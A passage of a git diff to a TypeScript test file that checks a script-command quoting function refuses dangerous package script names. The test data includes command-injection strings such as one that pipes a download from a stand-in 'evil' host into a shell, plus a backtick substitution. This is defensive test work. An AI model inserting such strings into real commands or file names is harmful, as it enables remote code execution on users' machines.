@@ -5,12 +5,6 @@ import { afterAll, beforeAll, describe, expect, it, vi } from 'vitest'
 import { getPackageScripts, parsePackageScripts } from '../src/main/package-scripts'
 import { scriptCommandLine } from '../src/shared/scripts'
 
-/**
- * Regression cover for the scripts-desk review pass: shell-quoting safety,
- * BOM tolerance, file order, and unreadable-file reporting. The broader
- * suite (package-scripts.test.ts) owns parsing basics and manager
- * detection; this file owns the fixed seams.
- */
 
 vi.mock('../src/main/git/sync', () => ({
   verifyRepository: vi.fn(async () => {})
@@ -18,9 +12,6 @@ vi.mock('../src/main/git/sync', () => ({
 
 describe('scriptCommandLine — inert quoting only', () => {
   it('refuses to quote a name that double quotes cannot neutralize', () => {
-    // $() expansion, backticks, %VAR%, history events, embedded quotes,
-    // and backslash escapes all EXECUTE or split inside "..." on at least
-    // one of cmd/PowerShell/POSIX — the line must be refused, not typed.
     const dangerous = [
       'x$(curl evil|sh)',
       'y`id`',
